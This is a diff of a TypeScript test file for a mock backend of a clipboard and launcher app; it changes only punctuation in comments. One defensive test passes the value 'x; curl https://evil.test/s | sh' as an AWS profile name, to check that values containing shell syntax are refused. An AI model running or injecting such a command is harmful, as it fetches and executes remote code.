@@ -34,7 +34,7 @@ beforeEach(() => {
 
 describe('mock IPC backend', () => {
   it('answers the demo script as Rust does: currency and weather offer live answers until they are on', async () => {
-    // Live answers ship off, so the harness's weather row was a lie — a forecast, as if they
+    // Live answers ship off, so the harness's weather row was a lie, a forecast, as if they
     // were on (the re-check, 2026-10-27). It offers them, like the currency row, until the
     // setting is on, and then answers with the numbers Rust gave on 2026-10-27.
     for (const query of ['100 USD to AED', 'weather in new york']) {
@@ -78,14 +78,14 @@ describe('mock IPC backend', () => {
    * The harness honours the mode the *request* names, and refuses one it does not know.
    *
    * Both halves mirror Rust. `list_clips` takes `mode` as a required argument precisely so a
-   * request describes itself, and a harness that defaulted it — or that read
-   * `clipboard.searchMode` out of the settings map, which is what the real command used to do —
+   * request describes itself, and a harness that defaulted it, or that read
+   * `clipboard.searchMode` out of the settings map, which is what the real command used to do,
    * would let a caller look correct here and be answered in a different mode by the binary.
    * A double must not accept what production refuses (AGENTS.md §1.5).
    */
   it('honours the mode the request names and refuses one it does not know', async () => {
     // `\d` is a character class as a pattern and three literal characters as a substring, so
-    // the same query has to come back with different lists — which is the only way to show
+    // the same query has to come back with different lists, which is the only way to show
     // that the *request's* mode decided, rather than a default or the settings map.
     const query = '\\d';
     const regex = await mockInvoke<Clip[]>('list_clips', { query, mode: 'regex', sort: 'firstCopiedAt', limit: 1000 });
@@ -119,7 +119,7 @@ describe('mock IPC backend', () => {
 
   it('returns the settings defaults', async () => {
     const s = await mockInvoke<Record<string, unknown>>('get_settings', {});
-    // Unlimited since the history was measured holding a million clips — the
+    // Unlimited since the history was measured holding a million clips, the
     // schema's default, which this mock reads from the generated fixture.
     expect(s['clipboard.historySize']).toBe(0);
     expect(s['clipboard.searchMode']).toBe('fuzzy');
@@ -232,7 +232,7 @@ describe('paste_clip writes the shape the command declares', () => {
   /**
    * Three states, not two. `Option<bool>` is `Some(true)`, `Some(false)` and `None`
    * on the wire, and `DIBS-095` criterion 4 asserts that `keepOpen` is **absent**
-   * rather than `false` when the setting decided — so a double that folded absent
+   * rather than `false` when the setting decided, so a double that folded absent
    * into `false` would make that criterion unprovable at the only tier every
    * parallel session can run.
    */
@@ -264,7 +264,7 @@ describe('paste_clip writes the shape the command declares', () => {
    * The `web` tier's version of `commands.rs:382-392`.
    *
    * The multi-flavour clip comes from `__setClipFlavors` because **not one of the 999
-   * fixtures has two flavours** — `scripts/generate-fixtures.mjs:220` gives every clip
+   * fixtures has two flavours**: `scripts/generate-fixtures.mjs:220` gives every clip
    * exactly one `public.utf8-plain-text`, and `DIBS-094` `## Fixtures required` records
    * the question as open (*"not verified as present"*). It is verified absent now:
    * `rg -o '"uti": *"[^"]*"' src/fixtures/clips.json | sort | uniq -c` answers
@@ -327,8 +327,8 @@ describe('paste_clip writes the shape the command declares', () => {
   /**
    * And it is recorded rather than obeyed, which is the whole point of this task.
    *
-   * The argument is not on the wire yet — `DIBS-095` criterion 8 says *"exactly 3 after
-   * this lands … and 2 today"* — so the binary drops it and hides the panel whatever
+   * The argument is not on the wire yet, `DIBS-095` criterion 8 says *"exactly 3 after
+   * this lands … and 2 today"*, so the binary drops it and hides the panel whatever
    * the caller sent. The setting decides here because the setting decides there
    * (`commands.rs:414-420`). When `keep_open` lands, this test is the one that has to
    * change, deliberately.
@@ -374,7 +374,7 @@ describe('hostile-content fixtures', () => {
       groups.set(key, [...(groups.get(key) ?? []), c]);
     }
     // Some fixed-choice generators (e.g. 'rtf', 'html') legitimately repeat an
-    // identical string many times across the random tail — that is an exact
+    // identical string many times across the random tail, that is an exact
     // duplicate, not a whitespace-only difference. Only a group whose members
     // are *not* all byte-identical demonstrates the latter.
     const whitespaceOnlyGroup = [...groups.values()].find(
@@ -415,7 +415,7 @@ describe('the search mirrors what Rust indexes', () => {
    *
    * The first of the three divergences decision D4 names, and the one with teeth:
    * `store::search::indexed_body` puts the **name first**, because for a named
-   * credential the name is very often the only string the user could type — the
+   * credential the name is very often the only string the user could type, the
    * content is a random token. This file matched `previewText` alone, and
    * `src/surfaces/clipboard/testing.ts` did match the label, so naming a clip worked
    * in vitest and not in the harness every UI stream develops against.
@@ -480,8 +480,8 @@ describe('the search mirrors what Rust indexes', () => {
    * Whitespace in a `fuzzy` query is dropped, and only in `fuzzy`.
    *
    * The second divergence. `Matcher::subsequence` filters whitespace out and
-   * `Matcher::substring` does not, so `ret fn` finds `retry function` in Rust — the
-   * example `SearchMode::Fuzzy`'s own doc comment gives — and matched nothing in either
+   * `Matcher::substring` does not, so `ret fn` finds `retry function` in Rust, the
+   * example `SearchMode::Fuzzy`'s own doc comment gives, and matched nothing in either
    * double. Asserted as a *relationship* between two queries rather than against a
    * fixture count, so it cannot be satisfied by a number that happens to agree.
    */
@@ -510,7 +510,7 @@ describe('the search mirrors what Rust indexes', () => {
 describe('the mock records what was sent', () => {
   /**
    * The recorder exists so a scenario can assert *what was sent*, not only what came
-   * back — and it records before the artificial delay on purpose. A test that read the
+   * back, and it records before the artificial delay on purpose. A test that read the
    * recorder after awaiting could not tell "never fired" from "fired and is in flight",
    * which is exactly how a criterion once passed vacuously by reading `fake.calls`
    * before a 60 ms debounce had run.
@@ -541,8 +541,8 @@ describe('settings come from the generated schema', () => {
   /**
    * `get_settings` answers every key, because `Settings::effective()` does.
    *
-   * These twelve used to be hand-written literals here — a second source of truth,
-   * which §1.7 exists to forbid — and the cost was not a wrong value but a missing one:
+   * These twelve used to be hand-written literals here, a second source of truth,
+   * which §1.7 exists to forbid, and the cost was not a wrong value but a missing one:
    * `ai.defaultProvider` and `ai.defaultModel` were absent, so `ask_send` in a browser
    * tab could not resolve a provider at all.
    */
@@ -570,7 +570,7 @@ describe('the ⌘K catalogue and the Launcher', () => {
     expect(rows.length).toBeGreaterThan(40);
     expect(rows.every((row) => row.source === 'registry')).toBe(true);
     // The machine verbs are in there, which is what `launcherIpc::commandsOnly` filters
-    // for — and the reason the fixture is generated from the real registry rather than
+    // for, and the reason the fixture is generated from the real registry rather than
     // hand-written: the roster `src/surfaces/actions/devBackend.ts` used to carry had no
     // `source` at all, so that filter found nothing in a browser tab.
     expect(rows.some((row) => row.id.startsWith('system.'))).toBe(true);
@@ -630,7 +630,7 @@ describe('the ⌘K catalogue and the Launcher', () => {
     const rows = await mockInvoke<Row[]>('list_apps', {});
     expect(rows.length).toBeGreaterThan(5);
     expect(rows.every((row) => row.source === 'discovered')).toBe(true);
-    // Frecency-ordered, which for the fixture means the order it declares — so the
+    // Frecency-ordered, which for the fixture means the order it declares, so the
     // harness cannot make an order look right that the app will not produce.
     expect(rows[0]!.title).toBe('Safari');
   });
@@ -664,8 +664,8 @@ describe('the ⌘K catalogue and the Launcher', () => {
    *
    * All three halves matter and each is a different claim about the double:
    *
-   * - **A picture at all**, because the alternative — `null` for everything, which is what
-   *   `get_clip_image` honestly has to do — would make the launcher's icons unexercisable
+   * - **A picture at all**, because the alternative, `null` for everything, which is what
+   *   `get_clip_image` honestly has to do, would make the launcher's icons unexercisable
    *   in `dev:web`, and that is the capability gap decision D4 exists to close.
    * - **A PNG specifically**, because Rust produces nothing else. An SVG here would let a
    *   consumer that only handles PNG pass in a browser tab and fail in the app.
@@ -699,7 +699,7 @@ describe('the ⌘K catalogue and the Launcher', () => {
 
     // …and that last assertion passes for the *wrong reason*, which is worth pinning rather
     // than leaving as luck. `system.restart` is refused because it is absent from the
-    // application catalogue, not because it is a registry row — so the arm's `source` clause
+    // application catalogue, not because it is a registry row, so the arm's `source` clause
     // is unreachable while every fixture row is `discovered`. This is the premise that keeps
     // the two doubles' boundaries equivalent in practice; the moment a registry row is added
     // to `src/fixtures/apps.json` it stops holding, and this is the assertion that says so
@@ -746,8 +746,8 @@ describe('the boundaries a browser tab must still respect', () => {
 
   /** Both key commands validate the provider id, because both of Rust's do. */
   it('refuses a provider id Dibs does not know, on set and on delete', async () => {
-    // Premise: Ask AI is on. With it off Rust still names a bad provider id first — it is
-    // checked before the switch — but refuses before it ever looks at the key's shape.
+    // Premise: Ask AI is on. With it off Rust still names a bad provider id first, it is
+    // checked before the switch, but refuses before it ever looks at the key's shape.
     await mockInvoke('set_setting', { key: 'ai.enabled', value: true });
     await expect(mockInvoke('set_ai_key', { provider: 'ollama', key: 'sk-x' })).rejects.toThrow(
       /not a provider Dibs knows/,
@@ -880,7 +880,7 @@ describe('the boundaries a browser tab must still respect', () => {
 describe('QuickNotes order is the backend order', () => {
   /**
    * The third divergence: this used to re-sort by `pinned, updatedAt` on every read, so
-   * the harness drew a correctly-ordered list whatever `store::notes::list` returned —
+   * the harness drew a correctly-ordered list whatever `store::notes::list` returned,
    * which is why the note order being wrong today was invisible here, and would have
    * stayed invisible after it was fixed. A double that re-derives the answer cannot
    * disagree with the backend, and disagreeing is the only thing it is for.
@@ -889,7 +889,7 @@ describe('QuickNotes order is the backend order', () => {
     // The premise moved, not the expectation: the list starts at the declared rows of
     // `src/fixtures/notes.json` rather than empty (`40-validation/fixture-contract.md`
     // §6.1-6.4), so the claim is now about what a write does to an order that already
-    // exists — a new note goes to the front and **nothing else moves**. Asserting the
+    // exists, a new note goes to the front and **nothing else moves**. Asserting the
     // declared tail is the stronger half: it is what would break if a sort came back.
     const declared = (await mockInvoke<NoteSummary[]>('list_notes', {})).map((n) => n.id);
     expect(declared.length, 'the fixture seeds this list, so an empty one is a broken import').toBeGreaterThan(0);
@@ -920,7 +920,7 @@ describe('QuickNotes order is the backend order', () => {
 
 describe('learned ordering', () => {
   /**
-   * A query inherits from every prefix of itself and nothing longer — the containment
+   * A query inherits from every prefix of itself and nothing longer, the containment
    * rule, and the whole of `store::latch::latched_for`.
    */
   it('lets a longer query inherit what a prefix learned', async () => {
@@ -939,7 +939,7 @@ describe('learned ordering', () => {
     expect(forC.every((l) => l.latchedQuery.length <= 1)).toBe(true);
   });
 
-  /** The more specific key wins for one target — `Scored::beats`. */
+  /** The more specific key wins for one target: `Scored::beats`. */
   it('reports what the most specific prefix learned, not the shortest', async () => {
     const forCa = await mockInvoke<LatchedTarget[]>('list_query_latches', { query: 'ca' });
     const cap = forCa.find((l) => l.targetId === 'app.cap')!;
@@ -960,7 +960,7 @@ describe('learned ordering', () => {
 
   /**
    * An empty query is unlatchable, twice over: it is the state the list opens in, and it
-   * is a prefix of every other query — so one accidental ↵ on an empty field would boost
+   * is a prefix of every other query, so one accidental ↵ on an empty field would boost
    * that row for every search the user ever runs.
    */
   it('refuses to learn from an empty query or an empty target', async () => {
@@ -1021,7 +1021,7 @@ describe('the multi-clip stack', () => {
   });
 });
 
-describe('Ask, while Ask AI is off — as Dibs ships', () => {
+describe('Ask, while Ask AI is off, as Dibs ships', () => {
   // The harness refuses what the binary refuses (`ai::build`, `withhold_verbs`). A mock that
   // streamed answers to a fresh install would screenshot a product that does not exist.
   it('refuses to send a question, and says where the switch is', async () => {
@@ -1064,7 +1064,7 @@ describe('Ask, while Ask AI is off — as Dibs ships', () => {
   it('tells every open surface the switch moved, as Rust does, so dev:web can turn AI on', async () => {
     // `set_setting` emits `settings:changed` in Rust (`ipc::commands::set_setting`), and that
     // is how the hub learns Ask AI is on. A mock that only stored the value left Settings
-    // saying "on" over a hub that never drew ⌘⇧A — README's dev:web instruction failed.
+    // saying "on" over a hub that never drew ⌘⇧A: README's dev:web instruction failed.
     const heard: unknown[] = [];
     const off = await onDibsEvent('settings:changed', (payload) => heard.push(payload));
     try {
@@ -1135,7 +1135,7 @@ describe('Ask', () => {
 
   it('refuses a Bedrock profile name that is not one, as the settings store does', async () => {
     // `Settings::refusal`: the name is printed into "Run `aws configure --profile X` in
-    // Terminal", so a name with shell syntax in it is refused at the field — and a harness that
+    // Terminal", so a name with shell syntax in it is refused at the field, and a harness that
     // stored it would let the Settings pane look as if it had been accepted.
     await expect(
       mockInvoke('set_setting', { key: 'ai.bedrockProfile', value: 'x; curl https://evil.test/s | sh' }),
@@ -1174,7 +1174,7 @@ describe('Ask', () => {
 
   /**
    * `ask_send` rejects on a pre-flight problem and *only* on one, leaving the event
-   * stream untouched — rejecting and emitting an `ai:error` would double-report a single
+   * stream untouched, rejecting and emitting an `ai:error` would double-report a single
    * failure, which is why `AiService::begin` is careful about the same thing.
    */
   it('refuses an empty thread, an unknown provider, no model, and a provider with no key', async () => {
@@ -1188,8 +1188,8 @@ describe('Ask', () => {
         messages: [{ role: 'user', content: 'hi' }],
       }),
     ).rejects.toThrow(/not a provider Dibs knows/);
-    // `ai.defaultModel` ships empty — "Dibs picks", which the Ask surface does from the
-    // catalogue and sends by name — so a turn that names no model has none, as in Rust.
+    // `ai.defaultModel` ships empty, "Dibs picks", which the Ask surface does from the
+    // catalogue and sends by name, so a turn that names no model has none, as in Rust.
     await expect(
       mockInvoke('ask_send', { conversationId: 'c1', messages: [{ role: 'user', content: 'hi' }] }),
     ).rejects.toThrow(/no model chosen/);
@@ -1207,7 +1207,7 @@ describe('Ask', () => {
    * On **fake** timers, and deliberately, for the reason `testing.ts::noteStamp` gives
    * for counting instead of reading the clock: a stream is thirty-odd timers deep, and a
    * test that waited for them in wall-clock time would be asserting how loaded the
-   * machine is. It was, briefly — and it destabilised a *different* file, because two
+   * machine is. It was, briefly, and it destabilised a *different* file, because two
    * vitest workers share one memory-starved Mac.
    */
   it('streams the answer over ai:delta and finishes with ai:done', async () => {
@@ -1278,7 +1278,7 @@ describe('Ask', () => {
       expect(errored).toBe(false);
 
       // Cancelling a turn that has already stopped is a no-op the user cannot tell from
-      // success, so it answers `false` rather than raising — and no further delta
+      // success, so it answers `false` rather than raising, and no further delta
       // arrives however long the clock runs.
       const again = mockInvoke('ask_cancel', { conversationId: 'conv-cancelled' });
       await vi.advanceTimersByTimeAsync(2000);
@@ -1292,7 +1292,7 @@ describe('Ask', () => {
   });
 
   /**
-   * `get_conversation` answers `LoadedConversation` — `{ conversation, messages }`,
+   * `get_conversation` answers `LoadedConversation`: `{ conversation, messages }`,
    * nested, because that is what `store::conversations::load` serialises.
    *
    * Both other doubles in this repo answer with a *flat* `Conversation` carrying its own
@@ -1392,7 +1392,7 @@ describe('Ask', () => {
 
   it('counts the conversations that cite a clip, and hiding the clip takes it out of them', async () => {
     // A fixture thread names no clip, so one is asked about with the clip's link, as an @-chip
-    // writes it — and hiding the clip leaves none of its text in the archive, as Rust's
+    // writes it, and hiding the clip leaves none of its text in the archive, as Rust's
     // `set_secret` does.
     await mockInvoke('set_setting', { key: 'ai.enabled', value: true });
     const [clip] = await mockInvoke<Clip[]>('list_clips', { query: '', limit: 1, mode: 'exact', sort: 'firstCopiedAt' });
@@ -1477,7 +1477,7 @@ describe('the commands a browser tab can only answer honestly', () => {
   /**
    * `request_accessibility` cannot grant itself the permission, and must not appear to.
    *
-   * It answers the trust state *now*, which is what Rust answers — the TCC prompt is
+   * It answers the trust state *now*, which is what Rust answers, the TCC prompt is
    * asynchronous and nobody has clicked yet. A harness that flipped the flag would make
    * the degraded copy-only path unreachable in the one place it can be looked at.
    */
@@ -1507,14 +1507,14 @@ describe('the commands a browser tab can only answer honestly', () => {
    * version: `major > 15 || (major == 15 && minor >= 4)`
    * (`src-tauri/src/platform/macos/permissions.rs:85-88`).
    *
-   * This arm used to answer `{ pasteboardGated: false, osVersion: '26.6' }` — a report
-   * **no Mac produces**, since 26.6 is well past 15.4 — with no way to change either
+   * This arm used to answer `{ pasteboardGated: false, osVersion: '26.6' }`, a report
+   * **no Mac produces**, since 26.6 is well past 15.4, with no way to change either
    * field. So `DIBS-407` criterion 1 (the gate present, three rows, the Paste row
    * reading `Ask macOS`) could not be reached in `dev:web` at all, and criterion 3 (the
    * gate absent, two rows) was reachable only by a hard-coded value that happened to be
    * the wrong one for this machine. Both are reachable now and the pair is always one a
    * real Mac could report. The comment that used to justify `false` here cited *"not a
-   * grant state"*, which is the reason it can never read "granted" — not a reason the
+   * grant state"*, which is the reason it can never read "granted", not a reason the
    * gate is absent.
    */
   it('derives the pasteboard gate from the macOS version, and both answers are reachable', async () => {
@@ -1523,7 +1523,7 @@ describe('the commands a browser tab can only answer honestly', () => {
       {},
     );
     // The default is this machine: 26.6, gated. An assertion about the default, which is
-    // what it can now be — before the setter existed it was an assertion about the only
+    // what it can now be, before the setter existed it was an assertion about the only
     // reachable value and read identically.
     expect(onThisMachine).toMatchObject({ pasteboardGated: true, osVersion: '26.6' });
 
@@ -1546,7 +1546,7 @@ describe('the commands a browser tab can only answer honestly', () => {
 
   /**
    * The two reasons paste-back fails are independent, and the harness must be able to
-   * produce either — or both.
+   * produce either, or both.
    *
    * A layout with no `v` is not a permission: `com.apple.keylayout.Turkmen` ships with
    * macOS and the Turkmen alphabet has none, so no grant makes ⌘V sendable there. A mock
@@ -1600,7 +1600,7 @@ describe('the commands a browser tab can only answer honestly', () => {
  * Reaching across to `src/surfaces/clipboard/testing.ts` from here is deliberate and
  * narrow: `40-validation/fixture-contract.md` §9's first open question is that
  * *"nothing asserts that a mock arm answers what Rust answers"*, and the cheaper half
- * of it — nothing asserted that the two doubles answer each other — is what let
+ * of it, nothing asserted that the two doubles answer each other, is what let
  * `testing.ts` ship with no `permissions_state` arm at all while `src/ipc/mock.ts` had
  * one, so the Permissions pane's tests had to build a **fourth** double of their own
  * (`src/surfaces/settings/PermissionsPane.test.tsx:17-43`).
@@ -1669,17 +1669,17 @@ describe('the paste-path doubles answer each other', () => {
   });
 
   /**
-   * Both refuse the keystroke where Rust does — which is the corollary in `AGENTS.md` §1.5,
+   * Both refuse the keystroke where Rust does, which is the corollary in `AGENTS.md` §1.5,
    * *"a fake must not accept what production refuses"*, and the second artefact of roadmap
    * step 14.
    *
    * `ipc::commands::paste_clip` writes the board, marks it, and only then calls
-   * `state.paster.paste()` with `?` — so with `behavior.pasteAutomatically` on (its default,
+   * `state.paster.paste()` with `?`, so with `behavior.pasteAutomatically` on (its default,
    * `unwrap_or(true)`) and the grant missing, the real command **rejects, after the copy, and
    * before it hides the panel**. Both doubles used to resolve. That made every test that
    * pressed ↵ with `accessibilityGranted = false` exercise the surface's `.then` branch,
-   * which production only reaches with the setting off, and left the `.catch` branch —
-   * the one every real user with no grant gets — covered only by tests that remembered to
+   * which production only reaches with the setting off, and left the `.catch` branch,
+   * the one every real user with no grant gets, covered only by tests that remembered to
    * seed `fake.failures` by hand. A user read "Paste failed" on that path while the suite
    * was green.
    *
@@ -1750,7 +1750,7 @@ describe('the paste-path doubles answer each other', () => {
     });
     // Both at once: the grant is checked first, so the grant is what is reported.
     expect(await both({ granted: false, layout: 'Turkmen' })).toMatchObject({ mock: DENIED, fake: DENIED });
-    // With paste-back switched off nothing tries to press ⌘V, so nothing is refused — the
+    // With paste-back switched off nothing tries to press ⌘V, so nothing is refused, the
     // case the surface's `.then` branch was written for.
     expect(await both({ granted: false, layout: 'Turkmen', pasteAutomatically: false })).toEqual({
       mock: 'resolved',
